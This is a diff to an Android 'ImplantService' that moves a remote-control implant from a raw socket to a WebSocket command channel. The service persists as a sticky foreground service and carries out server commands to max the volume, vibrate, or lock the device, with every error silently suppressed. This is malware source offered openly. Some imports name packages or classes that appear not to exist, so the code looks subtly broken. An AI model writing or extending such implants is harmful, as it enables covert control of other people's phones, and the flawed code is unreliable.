@@ -8,17 +8,16 @@ import android.media.AudioManager;
 import android.os.IBinder;
 import android.os.Vibrator;
 import android.app.admin.DevicePolicyManager;
-import java.io.*;
-import java.net.*;
+import org.java_websocket.client.WebSocketClient;
+import org.java_websocket.handlers.WebSocketClientHandler;
+import java.net.URI;
 
 public class ImplantService extends Service {
-    private Socket socket;
-    private PrintWriter out;
-    private BufferedReader in;
+    private WebSocketClient ws;
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
-        startForeground(1, buildNotification());
+        try { startForeground(1, buildNotification()); } catch (Exception e) {}
         connect();
         return START_STICKY;
     }
@@ -34,26 +33,39 @@ public class ImplantService extends Service {
     private void connect() {
         new Thread(() -> {
             try {
-                socket = new Socket("127.0.0.1", 8080);
-                out = new PrintWriter(socket.getOutputStream(), true);
-                in = new BufferedReader(new InputStreamReader(socket.getInputStream()));
-                out.println("GET /ws HTTP/1.1\r\nHost: 127.0.0.1\r\nUpgrade: websocket\r\nConnection: Upgrade\r\n\r\n");
-                String line;
-                while ((line = in.readLine()) != null) {
-                    if (line.contains("/sound_max")) {
-                        AudioManager am = (AudioManager) getSystemService(Context.AUDIO_SERVICE);
-                        am.setStreamVolume(AudioManager.STREAM_MUSIC,
-                            am.getStreamMaxVolume(AudioManager.STREAM_MUSIC), 0);
-                    } else if (line.contains("/vibrate")) {
-                        Vibrator v = (Vibrator) getSystemService(Context.VIBRATOR_SERVICE);
-                        if (v != null) v.vibrate(1000);
-                    } else if (line.contains("/lock")) {
-                        DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
-                        if (dpm != null) dpm.lockNow();
+                ws = new WebSocketClient(new URI("ws://127.0.0.1:8080/ws")) {
+                    @Override
+                    public void onOpen(org.java_websocket.handlers.ServerHandshake handshake) {
+                        send("{\"type\":\"hello\"}");
                     }
-                }
+                    @Override
+                    public void onMessage(String message) {
+                        handle(message);
+                    }
+                    @Override
+                    public void onClose(int code, String reason, boolean remote) {}
+                    @Override
+                    public void onError(Exception ex) {}
+                };
+                ws.connectBlocking();
             } catch (Exception e) {}
         }).start();
+    }
+
+    private void handle(String message) {
+        try {
+            if (message.contains("/sound_max")) {
+                AudioManager am = (AudioManager) getSystemService(Context.AUDIO_SERVICE);
+                am.setStreamVolume(AudioManager.STREAM_MUSIC,
+                    am.getStreamMaxVolume(AudioManager.STREAM_MUSIC), 0);
+            } else if (message.contains("/vibrate")) {
+                Vibrator v = (Vibrator) getSystemService(Context.VIBRATOR_SERVICE);
+                if (v != null) v.vibrate(1000);
+            } else if (message.contains("/lock")) {
+                DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
+                if (dpm != null) dpm.lockNow();
+            }
+        } catch (Exception e) {}
     }
 
     @Override
